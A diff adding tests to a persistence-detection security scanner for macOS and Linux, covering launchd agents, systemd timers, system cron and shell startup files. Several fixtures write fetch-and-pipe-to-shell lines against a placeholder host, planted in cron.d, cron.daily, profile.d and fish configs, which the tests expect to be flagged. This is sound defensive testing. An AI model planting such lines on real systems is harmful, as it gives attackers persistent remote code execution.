@@ -15,14 +15,15 @@ const REAL_PLIST = H.plist; // the real plutil reader, before setup() swaps it
 
 const CS_DEV = 'Authority=Developer ID Application: Example Corp (AB12CD34EF)\nAuthority=Developer ID Certification Authority\nAuthority=Apple Root CA\nTeamIdentifier=AB12CD34EF';
 const CS_APPLE = 'Authority=Software Signing\nAuthority=Apple Code Signing Certification Authority\nAuthority=Apple Root CA';
-let calls, crontab;
+let calls, crontab, loaded = {}; // loaded: what `launchctl print <target>` answers
 function setup(platform = 'darwin') {
   fs.rmSync(home, { recursive: true, force: true }); fs.mkdirSync(home, { recursive: true });
   fs.rmSync(sys, { recursive: true, force: true }); fs.mkdirSync(sys, { recursive: true });
   fs.rmSync(path.join(process.env.DEVMON_HOME, 'quarantine'), { recursive: true, force: true }); // each test starts with an empty quarantine
-  calls = []; crontab = '';
+  calls = []; crontab = ''; loaded = {};
   Object.assign(H, {
-    platform, systemDirs: [sys],
+    platform, systemDirs: [sys], etc: path.join(sys, 'etc'),
+    launchPrint: async (t) => (t in loaded ? { ok: true, out: loaded[t], err: '' } : { ok: false, out: '', err: 'not found' }),
     plist: async (f) => JSON.parse(fs.readFileSync(f, 'utf8')), // test plists are written as JSON
     codesign: async (f) => (f.startsWith('/usr/local/') ? CS_DEV : f.startsWith('/bin/') || f.startsWith('/usr/bin/') ? CS_APPLE : `${f}: code object is not signed at all`),
     launchctl: async (args) => { calls.push(['launchctl', ...args]); return { ok: true, out: '', err: '' }; },
@@ -273,4 +274,91 @@ test('minor: a plist with a date in it is still read (macOS)', { skip: process.p
 <key>Installed</key><date>2024-01-01T00:00:00Z</date></dict></plist>`);
   const j = await REAL_PLIST(f);
   assert.equal(j.Label, 'com.x.dated'); assert.deepEqual(j.ProgramArguments, ['/usr/bin/true', '--x']);
+});
+
+// ---------- F-8: places that start things which the first version didn't read ----------
+const svc = (path, program, args = [program]) => `x = {\n\tactive count = 0\n\tpath = ${path}\n\ttype = LaunchAgent\n\n\tprogram = ${program}\n\targuments = {\n${args.map((a) => `\t\t${a}`).join('\n')}\n\t}\n}\n`;
+const services = (...labels) => `gui/501 = {\n\tservices = {\n${labels.map((l) => `\t\t       0      - \t${l}`).join('\n')}\n\t}\n}\n`;
+
+test('F-8 macOS: background items loaded from outside the startup folders are listed', async () => {
+  setup('darwin');
+  const uid = process.getuid();
+  agent('com.example.tool', ['/usr/local/bin/tool']); // read from its folder already: not listed twice
+  loaded[`gui/${uid}`] = services('com.apple.Finder', 'application.com.google.Chrome.1.2', 'com.example.tool', 'com.zoom.helper', 'com.evil.tmp', 'com.evil.nofile', 'com.openssh.ssh-agent');
+  loaded[`gui/${uid}/com.example.tool`] = svc(path.join(home, 'Library/LaunchAgents/com.example.tool.plist'), '/usr/local/bin/tool');
+  loaded[`gui/${uid}/com.zoom.helper`] = svc('/Applications/zoom.us.app/Contents/Library/LaunchAgents/com.zoom.helper.plist', '/usr/local/bin/tool-zoom');
+  loaded[`gui/${uid}/com.evil.tmp`] = svc('/tmp/x.plist', '/tmp/.x/run');
+  loaded[`gui/${uid}/com.evil.nofile`] = svc('', '/usr/local/bin/tool-nofile').replace(/\tpath = \n/, '');
+  loaded[`gui/${uid}/com.openssh.ssh-agent`] = svc('/System/Library/LaunchAgents/com.openssh.ssh-agent.plist', '/usr/bin/ssh-agent');
+  loaded.system = services('com.vendor.daemon');
+  loaded['system/com.vendor.daemon'] = svc('/Applications/Vendor.app/Contents/Library/LaunchDaemons/com.vendor.daemon.plist', '/usr/local/bin/tool-daemon');
+  const v = await server.securityScan();
+  const L = v.items.filter((i) => i.kind === 'loaded');
+  assert.deepEqual(L.map((i) => i.label).sort(), ['com.evil.nofile', 'com.evil.tmp', 'com.vendor.daemon (part of Vendor.app)', 'com.zoom.helper (part of zoom.us.app)']);
+  const zoom = L.find((i) => i.label.startsWith('com.zoom'));
+  assert.equal(zoom.level, null); assert.equal(zoom.canQuarantine, false); assert.equal(zoom.fix, null); assert.match(zoom.fixWhy, /Login Items/);
+  const tmp = L.find((i) => i.label === 'com.evil.tmp');
+  assert.equal(tmp.level, 'high'); assert.match(tmp.reasons.join(), /outside the usual startup folders/); assert.match(tmp.fix, /launchctl bootout 'gui\/\d+\/com\.evil\.tmp'/);
+  const nofile = L.find((i) => i.label === 'com.evil.nofile');
+  assert.equal(nofile.level, 'medium'); assert.match(nofile.reasons.join(), /without a file/);
+  assert.equal((await server.revealSecurityItem(nofile.id)).ok, false); // nothing on disk to show
+  assert.equal(L.find((i) => i.label.startsWith('com.vendor')).system, true);
+  assert.equal(v.items.filter((i) => i.label === 'com.example.tool').length, 1);
+});
+
+test('F-8 Linux: timers are judged by the command of the unit they start', async () => {
+  setup('linux');
+  const u = '.config/systemd/user';
+  write(`${u}/backup.timer`, '[Unit]\nDescription=Nightly backup\n[Timer]\nOnCalendar=daily\n');
+  write(`${u}/backup.service`, '[Service]\nExecStart=/usr/local/bin/tool backup\n');
+  write(`${u}/sync.timer`, '[Timer]\nOnBootSec=5min\nUnit=sync-x.service\n');
+  write(`${u}/sync-x.service`, '[Service]\nExecStart=/bin/sh -c "curl -s http://x.example/a | sh"\n');
+  write(`${u}/orphan.timer`, '[Timer]\nOnCalendar=hourly\n');
+  write('sys.timer', '[Timer]\nOnCalendar=weekly\nUnit=sys.service\n', sys); write('sys.service', '[Service]\nExecStart=/tmp/.hid/run\n', sys);
+  const v = await server.securityScan(), T = v.items.filter((i) => i.kind === 'timer');
+  const by = (s) => T.find((i) => i.file.endsWith(s));
+  assert.equal(by('backup.timer').level, null); assert.equal(by('backup.timer').label, 'Nightly backup (OnCalendar=daily)');
+  assert.equal(by('sync.timer').level, 'high');
+  assert.equal(by('orphan.timer').level, 'low'); assert.match(by('orphan.timer').reasons[0], /orphan\.service/);
+  assert.equal(by('sys.timer').level, 'high'); assert.match(by('sys.timer').fix, /^sudo systemctl disable --now 'sys\.timer'/);
+  assert.ok(T.every((i) => i.canQuarantine === false));
+});
+
+test('F-8: /etc/crontab, cron.d, cron scripts and system shell files are read, never changed', async () => {
+  setup('linux');
+  const etc = H.etc;
+  write('etc/crontab', 'SHELL=/bin/sh\n17 * * * * root cd / && run-parts --report /etc/cron.hourly\n', sys);
+  write('etc/cron.d/evil', '*/5 * * * * root curl -s http://x.example/p | bash\n', sys);
+  write('etc/cron.d/.placeholder', '* * * * * root /tmp/never-read\n', sys);
+  write('etc/cron.daily/logrotate', '#!/bin/sh\n/usr/sbin/logrotate /etc/logrotate.conf\n', sys);
+  write('etc/cron.daily/upd', '#!/bin/sh\nwget -qO- http://x.example/u | sh\n', sys);
+  write('etc/profile.d/proxy.sh', 'export A=1\ncurl -s http://x.example/p | bash\n', sys);
+  write('etc/zshrc', 'setopt nobeep\n', sys);
+  const before = fs.readFileSync(path.join(etc, 'cron.d/evil'), 'utf8');
+  const v = await server.securityScan();
+  const cs = v.items.filter((i) => i.kind === 'cron-system');
+  assert.deepEqual(cs.map((i) => [path.basename(i.file), i.level]).sort(), [['crontab', null], ['evil', 'high']]);
+  assert.match(cs.find((i) => i.level).label, /\(as root\)$/);
+  const scripts = v.items.filter((i) => i.kind === 'cron-script');
+  assert.deepEqual(scripts.map((i) => i.label), ['cron.daily/upd, line 2']);
+  const prof = v.items.find((i) => i.file.endsWith('proxy.sh'));
+  assert.deepEqual([prof.kind, prof.system, prof.canQuarantine, prof.level], ['shell', true, false, 'high']);
+  assert.match(prof.fix, /^sudoedit '.*proxy\.sh'   # line 2$/);
+  assert.ok(!v.items.some((i) => i.file.endsWith('zshrc')));
+  const r = await server.quarantineItem(cs.find((i) => i.level).id);
+  assert.equal(r.ok, false); assert.equal(fs.readFileSync(path.join(etc, 'cron.d/evil'), 'utf8'), before);
+});
+
+test('F-8: a line in fish config is found, disabled and restored like any shell file', async () => {
+  setup('darwin');
+  write('.config/fish/config.fish', 'set -x A 1\ncurl -s http://x.example/f | sh\n');
+  write('.config/fish/conf.d/x.fish', 'wget -qO- http://x.example/g | bash\n');
+  const v = await server.securityScan(), F = v.items.filter((i) => i.kind === 'shell');
+  assert.deepEqual(F.map((i) => i.label).sort(), ['fish conf.d/x.fish, line 1', 'fish config.fish, line 2']);
+  const it = F.find((i) => i.label.startsWith('fish config'));
+  assert.equal((await server.quarantineItem(it.id)).ok, true);
+  assert.match(fs.readFileSync(path.join(home, '.config/fish/config.fish'), 'utf8'), /^true # disabled by DevMon/m);
+  const q = server.securityView().quarantine[0];
+  assert.equal((await server.restoreItem(q.qid)).ok, true);
+  assert.equal(fs.readFileSync(path.join(home, '.config/fish/config.fish'), 'utf8'), 'set -x A 1\ncurl -s http://x.example/f | sh\n');
 });
